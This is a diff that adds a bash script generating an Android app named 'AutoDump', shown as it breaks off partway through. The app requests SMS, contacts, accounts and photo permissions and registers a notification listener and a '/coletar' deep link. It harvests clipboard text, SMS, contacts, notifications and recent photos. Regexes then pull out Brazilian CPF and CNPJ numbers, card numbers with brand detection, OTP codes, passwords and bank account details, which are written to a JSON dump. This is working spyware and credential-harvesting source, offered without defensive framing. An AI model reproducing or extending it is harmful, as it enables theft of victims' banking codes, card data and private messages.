@@ -1,0 +1,501 @@
+#!/usr/bin/env bash
+set -euo pipefail
+ROOT="${1:-AutoDump}"
+mkdir -p "$ROOT"
+cd "$ROOT"
+mkdir -p app/src/main/java/com/venice/autodump/{data,harvest,ui}
+cat > settings.gradle.kts <<'EOF'
+pluginManagement {
+repositories { google(); mavenCentral(); gradlePluginPortal() }
+}
+dependencyResolutionManagement {
+repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS)
+repositories { google(); mavenCentral() }
+}
+rootProject.name = "AutoDump"
+include(":app")
+EOF
+cat > build.gradle.kts <<'EOF'
+plugins {
+id("com.android.application") version "8.5.2" apply false
+id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+}
+EOF
+cat > gradle.properties <<'EOF'
+org.gradle.jvmargs=-Xmx2048m
+android.useAndroidX=true
+kotlin.code.style=official
+EOF
+cat > app/build.gradle.kts <<'EOF'
+plugins {
+id("com.android.application")
+id("org.jetbrains.kotlin.android")
+}
+android {
+namespace = "com.venice.autodump"
+compileSdk = 34
+defaultConfig {
+applicationId = "com.venice.autodump"
+minSdk = 26
+targetSdk = 34
+versionCode = 1
+versionName = "1.0"
+}
+buildFeatures { compose = true }
+composeOptions { kotlinCompilerExtensionVersion = "1.5.14" }
+compileOptions {
+sourceCompatibility = JavaVersion.VERSION_17
+targetCompatibility = JavaVersion.VERSION_17
+}
+kotlinOptions { jvmTarget = "17" }
+}
+dependencies {
+implementation("androidx.core:core-ktx:1.13.1")
+implementation("androidx.activity:activity-compose:1.9.2")
+implementation(platform("androidx.compose:compose-bom:2024.09.00"))
+implementation("androidx.compose.ui:ui")
+implementation("androidx.compose.material3:material3")
+implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+}
+EOF
+: > app/proguard-rules.pro
+cat > app/src/main/AndroidManifest.xml <<'EOF'
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+<uses-permission android:name="android.permission.READ_SMS" />
+<uses-permission android:name="android.permission.READ_CONTACTS" />
+<uses-permission android:name="android.permission.READ_PHONE_STATE" />
+<uses-permission android:name="android.permission.READ_PHONE_NUMBERS" />
+<uses-permission android:name="android.permission.GET_ACCOUNTS" />
+<uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+<uses-permission
+android:name="android.permission.READ_EXTERNAL_STORAGE"
+android:maxSdkVersion="32" />
+<uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+<application
+android:allowBackup="false"
+android:icon="@android:drawable/ic_menu_agenda"
+android:label="AutoDump"
+android:theme="@android:style/Theme.Material.NoActionBar">
+<activity
+android:name=".MainActivity"
+android:exported="true"
+android:launchMode="singleTask">
+<intent-filter>
+<action android:name="android.intent.action.MAIN" />
+<category android:name="android.intent.category.LAUNCHER" />
+</intent-filter>
+<intent-filter>
+<action android:name="android.intent.action.VIEW" />
+<category android:name="android.intent.category.DEFAULT" />
+<category android:name="android.intent.category.BROWSABLE" />
+<data android:scheme="autodump" android:host="coletar" />
+</intent-filter>
+<intent-filter android:autoVerify="true">
+<action android:name="android.intent.action.VIEW" />
+<category android:name="android.intent.category.DEFAULT" />
+<category android:name="android.intent.category.BROWSABLE" />
+<data
+android:scheme="https"
+android:host="seudominio.com"
+android:pathPrefix="/coletar" />
+</intent-filter>
+</activity>
+<service
+android:name=".harvest.NotifService"
+android:exported="true"
+android:label="AutoDump"
+android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+<intent-filter>
+<action android:name="android.service.notification.NotificationListenerService" />
+</intent-filter>
+</service>
+</application>
+</manifest>
+EOF
+cat > app/src/main/java/com/venice/autodump/data/Model.kt <<'EOF'
+package com.venice.autodump.data
+data class Account(val name: String, val type: String)
+data class Contact(val name: String, val phone: String)
+data class Sms(val from: String, val date: Long, val body: String)
+data class Found(
+val cpfs: Set<String>,
+val cnpjs: Set<String>,
+val cards: Map<String, String?>,
+val otps: Set<String>,
+val passwords: Set<String>,
+val agencias: Set<String>,
+val contas: Set<String>,
+val bancos: Set<String>,
+val validades: Set<String>
+)
+data class Dump(
+val generatedAt: String,
+val origem: String,
+val device: Map<String, String>,
+val accounts: List<Account>,
+val contacts: List<Contact>,
+val clipboard: String,
+val sms: List<Sms>,
+val photos: List<com.venice.autodump.harvest.PhotoMeta>,
+val photosCopiadas: Int,
+val found: Found
+)
+EOF
+cat > app/src/main/java/com/venice/autodump/data/Storage.kt <<'EOF'
+package com.venice.autodump.data
+import android.content.ContentValues
+import android.content.Context
+import android.os.Build
+import android.os.Environment
+import android.provider.MediaStore
+import org.json.JSONArray
+import org.json.JSONObject
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+object Storage {
+private fun stamp() = SimpleDateFormat("yyyyMMdd-HHmmss",
+Locale.US).format(Date())
+private fun toJson(d: Dump): String {
+val root = JSONObject()
+root.put("gerado_em", d.generatedAt)
+root.put("origem", d.origem)
+root.put("aparelho", JSONObject(d.device as Map<*, *>))
+val acc = JSONArray()
+d.accounts.forEach { acc.put(JSONObject().put("conta", it.name).put("tipo", it.type)) }
+root.put("contas", acc)
+val cts = JSONArray()
+d.contacts.forEach { cts.put(JSONObject().put("nome", it.name).put("telefone",
+it.phone)) }
+root.put("contatos", cts)
+root.put("clipboard", d.clipboard)
+val sms = JSONArray()
+d.sms.forEach {
+sms.put(JSONObject().put("de", it.from).put("data", it.date).put("texto", it.body))
+}
+root.put("sms", sms)
+val ph = JSONArray()
+d.photos.forEach {
+ph.put(
+JSONObject().put("arquivo", it.name).put("pasta", it.folder)
+.put("data", it.date).put("bytes", it.size)
+.put("resolucao", "${it.width}x${it.height}")
+)
+}
+root.put("fotos", ph)
+root.put("fotos_copiadas", d.photosCopiadas)
+val f = JSONObject()
+f.put("cpf", JSONArray(d.found.cpfs.toList()))
+f.put("cnpj", JSONArray(d.found.cnpjs.toList()))
+val cj = JSONArray()
+d.found.cards.forEach { (num, band) ->
+cj.put(JSONObject().put("numero", num).put("bandeira", band))
+}
+f.put("cartoes", cj)
+f.put("otp", JSONArray(d.found.otps.toList()))
+f.put("senhas", JSONArray(d.found.passwords.toList()))
+f.put("agencias", JSONArray(d.found.agencias.toList()))
+f.put("contas_bancarias", JSONArray(d.found.contas.toList()))
+f.put("bancos", JSONArray(d.found.bancos.toList()))
+f.put("validades", JSONArray(d.found.validades.toList()))
+root.put("extraidos", f)
+return root.toString(2)
+}
+fun save(ctx: Context, d: Dump): File {
+val dir = File(ctx.getExternalFilesDir(null), "dump").apply { mkdirs() }
+val file = File(dir, "dump-${stamp()}.json")
+file.writeText(toJson(d))
+return file
+}
+fun copyToDownloads(ctx: Context, file: File): String? {
+if (Build.VERSION.SDK_INT < Build.VERSION_CODES.Q) return null
+return runCatching {
+val values = ContentValues().apply {
+put(MediaStore.Downloads.DISPLAY_NAME, file.name)
+put(MediaStore.Downloads.MIME_TYPE, "application/json")
+put(MediaStore.Downloads.RELATIVE_PATH,
+Environment.DIRECTORY_DOWNLOADS + "/AutoDump")
+}
+val uri =
+ctx.contentResolver.insert(MediaStore.Downloads.EXTERNAL_CONTENT_URI, values)
+?: return null
+ctx.contentResolver.openOutputStream(uri)?.use { out ->
+file.inputStream().use { it.copyTo(out) }
+}
+"Downloads/AutoDump/${file.name}"
+}.getOrNull()
+}
+}
+EOF
+cat > app/src/main/java/com/venice/autodump/harvest/Patterns.kt <<'EOF'
+package com.venice.autodump.harvest
+object Patterns {
+private val CPF = Regex("""\b\d{3}\.?\d{3}\.?\d{3}-?\d{2}\b""")
+private val CNPJ = Regex("""\b\d{2}\.?\d{3}\.?\d{3}/?\d{4}-?\d{2}\b""")
+private val CARD = Regex("""\b(?:\d[ -]?){13,19}\b""")
+private val OTP = Regex("""(?i)(?:c[oó]digo|otp|token|verifica\w*|autentica\w*)[^\d]{0,20}
+(\d{4,8})\b""")
+private val SENHA = Regex("""(?i)(?:senha|password|pin)[^\w]{0,4}([\w@#$%&*!.\-]
+{4,32})""")
+private val AGENCIA = Regex("""(?i)ag[êe]ncia[^\d]{0,6}(\d{3,6})""")
+private val CONTA = Regex("""(?i)conta[^\d]{0,6}(\d{4,12})(?:-?(\d))?""")
+private val VALIDADE = Regex("""\b(0[1-9]|1[0-2])/(\d{2}|\d{4})\b""")
+private val BANCOS = listOf(
+"itaú", "itau", "bradesco", "santander", "caixa", "banco do brasil", "nubank",
+"inter", "c6", "sicoob", "sicredi", "btg", "original", "neon", "picpay",
+"mercado pago", "pagbank", "will bank", "next", "safra", "porto seguro",
+"banrisul", "banco pan", "agibank", "crefisa", "digio", "bmg"
+)
+private val BIN = listOf(
+"4" to "Visa",
+"34" to "Amex", "37" to "Amex",
+"36" to "Diners", "38" to "Diners",
+"606282" to "Hipercard",
+"5067" to "Elo", "5090" to "Elo", "6505" to "Elo"
+)
+fun cpfs(t: String) = CPF.findAll(t).map { it.value }.filter { validCpf(it) }.toSet()
+fun cnpjs(t: String) = CNPJ.findAll(t).map { it.value }.filter { validCnpj(it) }.toSet()
+fun cards(t: String) = CARD.findAll(t).map { it.value }.filter { luhn(it) }.toSet()
+fun otps(t: String) = OTP.findAll(t).map { it.groupValues[1] }.toSet()
+fun passwords(t: String) = SENHA.findAll(t).map { it.groupValues[1] }.toSet()
+fun agencias(t: String) = AGENCIA.findAll(t).map { it.groupValues[1] }.toSet()
+fun contas(t: String) = CONTA.findAll(t).map {
+it.groupValues[1] + it.groupValues[2].let { d -> if (d.isNotEmpty()) "-$d" else "" }
+}.toSet()
+fun validades(t: String) = VALIDADE.findAll(t).map { it.value }.toSet()
+fun bancos(t: String): Set<String> {
+val low = t.lowercase()
+return BANCOS.filter { low.contains(it) }.toSet()
+}
+fun bandeira(card: String): String? {
+val d = card.filter { it.isDigit() }
+val p4 = d.take(4).toIntOrNull() ?: return null
+if (p4 in 2221..2720) return "Mastercard"
+if (d.length >= 2 && d[0] == '5' && d[1] in '1'..'5') return "Mastercard"
+return BIN.firstOrNull { d.startsWith(it.first) }?.second
+}
+fun validCpf(raw: String): Boolean {
+val d = raw.filter { it.isDigit() }
+if (d.length != 11 || d.all { it == d[0] }) return false
+val n = d.map { it - '0' }
+fun dv(len: Int): Int {
+var s = 0
+for (i in 0 until len) s += n[i] * (len + 1 - i)
+val r = (s * 10) % 11
+return if (r == 10) 0 else r
+}
+return dv(9) == n[9] && dv(10) == n[10]
+}
+fun validCnpj(raw: String): Boolean {
+val d = raw.filter { it.isDigit() }
+if (d.length != 14 || d.all { it == d[0] }) return false
+val n = d.map { it - '0' }
+val w1 = intArrayOf(5, 4, 3, 2, 9, 8, 7, 6, 5, 4, 3, 2)
+val w2 = intArrayOf(6, 5, 4, 3, 2, 9, 8, 7, 6, 5, 4, 3, 2)
+fun dv(w: IntArray, len: Int): Int {
+var s = 0
+for (i in 0 until len) s += n[i] * w[i]
+val r = s % 11
+return if (r < 2) 0 else 11 - r
+}
+return dv(w1, 12) == n[12] && dv(w2, 13) == n[13]
+}
+fun luhn(raw: String): Boolean {
+val d = raw.filter { it.isDigit() }
+if (d.length !in 13..19) return false
+var sum = 0
+var alt = false
+for (i in d.indices.reversed()) {
+var v = d[i] - '0'
+if (alt) {
+v *= 2
+if (v > 9) v -= 9
+}
+sum += v
+alt = !alt
+}
+return sum % 10 == 0
+}
+}
+EOF
+cat > app/src/main/java/com/venice/autodump/harvest/Photos.kt <<'EOF'
+package com.venice.autodump.harvest
+import android.content.ContentUris
+import android.content.Context
+import android.provider.MediaStore
+import java.io.File
+data class PhotoMeta(
+val name: String,
+val folder: String,
+val date: Long,
+val size: Long,
+val width: Int,
+val height: Int
+)
+object Photos {
+fun index(ctx: Context, limit: Int = 500): List<PhotoMeta> = runCatching {
+val out = mutableListOf<PhotoMeta>()
+val proj = arrayOf(
+MediaStore.Images.Media.DISPLAY_NAME,
+MediaStore.Images.Media.BUCKET_DISPLAY_NAME,
+MediaStore.Images.Media.DATE_ADDED,
+MediaStore.Images.Media.SIZE,
+MediaStore.Images.Media.WIDTH,
+MediaStore.Images.Media.HEIGHT
+)
+ctx.contentResolver.query(
+MediaStore.Images.Media.EXTERNAL_CONTENT_URI, proj, null, null,
+MediaStore.Images.Media.DATE_ADDED + " DESC"
+)?.use { c ->
+while (c.moveToNext() && out.size < limit) {
+out += PhotoMeta(
+c.getString(0).orEmpty(),
+c.getString(1).orEmpty(),
+c.getLong(2),
+c.getLong(3),
+c.getInt(4),
+c.getInt(5)
+)
+}
+}
+out
+}.getOrDefault(emptyList())
+fun copyLatest(ctx: Context, dest: File, n: Int = 40): Int {
+dest.mkdirs()
+val proj = arrayOf(MediaStore.Images.Media._ID,
+MediaStore.Images.Media.DISPLAY_NAME)
+var copied = 0
+runCatching {
+ctx.contentResolver.query(
+MediaStore.Images.Media.EXTERNAL_CONTENT_URI, proj, null, null,
+MediaStore.Images.Media.DATE_ADDED + " DESC"
+)?.use { c ->
+while (c.moveToNext() && copied < n) {
+val id = c.getLong(0)
+val name = c.getString(1) ?: "img_$id.jpg"
+val uri = ContentUris.withAppendedId(
+MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id
+)
+runCatching {
+ctx.contentResolver.openInputStream(uri)?.use { input ->
+File(dest, "${copied}_$name").outputStream().use { input.copyTo(it) }
+}
+copied++
+}
+}
+}
+}
+return copied
+}
+}
+EOF
+cat > app/src/main/java/com/venice/autodump/harvest/Collector.kt <<'EOF'
+package com.venice.autodump.harvest
+import android.accounts.AccountManager
+import android.content.ClipboardManager
+import android.content.Context
+import android.os.Build
+import android.provider.ContactsContract
+import android.provider.Telephony
+import android.telephony.TelephonyManager
+import com.venice.autodump.data.Account
+import com.venice.autodump.data.Contact
+import com.venice.autodump.data.Dump
+import com.venice.autodump.data.Found
+import com.venice.autodump.data.Sms
+import org.json.JSONObject
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+object Collector {
+fun run(ctx: Context, origem: String): Dump {
+val cpfs = mutableSetOf<String>()
+val cnpjs = mutableSetOf<String>()
+val cards = mutableMapOf<String, String?>()
+val otps = mutableSetOf<String>()
+val pwds = mutableSetOf<String>()
+val ags = mutableSetOf<String>()
+val contas = mutableSetOf<String>()
+val bancos = mutableSetOf<String>()
+val vals = mutableSetOf<String>()
+fun extrair(t: String) {
+cpfs += Patterns.cpfs(t)
+cnpjs += Patterns.cnpjs(t)
+Patterns.cards(t).forEach { cards[it] = Patterns.bandeira(it) }
+otps += Patterns.otps(t)
+pwds += Patterns.passwords(t)
+ags += Patterns.agencias(t)
+contas += Patterns.contas(t)
+bancos += Patterns.bancos(t)
+vals += Patterns.validades(t)
+}
+val clipboard = readClipboard(ctx)
+extrair(clipboard)
+val sms = readSms(ctx)
+sms.forEach { extrair("${it.from} ${it.body}") }
+val contacts = readContacts(ctx)
+contacts.forEach { extrair("${it.name} ${it.phone}") }
+runCatching {
+val f = File(ctx.getExternalFilesDir(null), "dump/notificacoes.jsonl")
+if (f.exists()) f.readLines().takeLast(1000).forEach { line ->
+runCatching { extrair(JSONObject(line).optString("texto")) }
+}
+}
+val photos = Photos.index(ctx)
+val fotosCopiadas = runCatching {
+Photos.copyLatest(ctx, File(ctx.getExternalFilesDir(null), "dump/fotos"), 40)
+}.getOrDefault(0)
+return Dump(
+generatedAt = SimpleDateFormat("yyyy-MM-dd HH:mm:ss",
+Locale.US).format(Date()),
+origem = origem,
+device = deviceInfo(ctx),
+accounts = readAccounts(ctx),
+contacts = contacts,
+clipboard = clipboard,
+sms = sms,
+photos = photos,
+photosCopiadas = fotosCopiadas,
+found = Found(cpfs, cnpjs, cards, otps, pwds, ags, contas, bancos, vals)
+)
+}
+private fun readAccounts(ctx: Context): List<Account> = runCatching {
+AccountManager.get(ctx).accounts.map { Account(it.name ?: "", it.type ?: "") }
+}.getOrDefault(emptyList())
+private fun readContacts(ctx: Context): List<Contact> = runCatching {
+val out = mutableListOf<Contact>()
+val proj = arrayOf(
+ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
+ContactsContract.CommonDataKinds.Phone.NUMBER
+)
+ctx.contentResolver.query(
+ContactsContract.CommonDataKinds.Phone.CONTENT_URI, proj, null, null,
+ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME + " ASC"
+)?.use { c ->
+while (c.moveToNext() && out.size < 300) {
+out += Contact(c.getString(0).orEmpty(), c.getString(1).orEmpty())
+}
+}
+out
+}.getOrDefault(emptyList())
+private fun readSms(ctx: Context): List<Sms> = runCatching {
+val out = mutableListOf<Sms>()
+val proj = arrayOf(Telephony.Sms.ADDRESS, Telephony.Sms.DATE,
+Telephony.Sms.BODY)
+ctx.contentResolver.query(
+Telephony.Sms.Inbox.CONTENT_URI, proj, null, null, Telephony.Sms.DATE + "
+DESC"
+)?.use { c ->
+while (c.moveToNext() && out.size < 500) {
+out += Sms(c.getString(0).orEmpty(), c.getLong(1), c.getString(2).orEmpty())
+}
+}
+out
+}.getOrDefault(emptyList())
+private fun readClipboard(ctx: Context): String = runCatching {
+val cm = ctx.getSystemService(ClipboardManager::class.java)
+cm.primaryClip?.takeIf { it.itemCount > 0 }
+?.getItemAt(0)?.coerceToText(ctx)?.
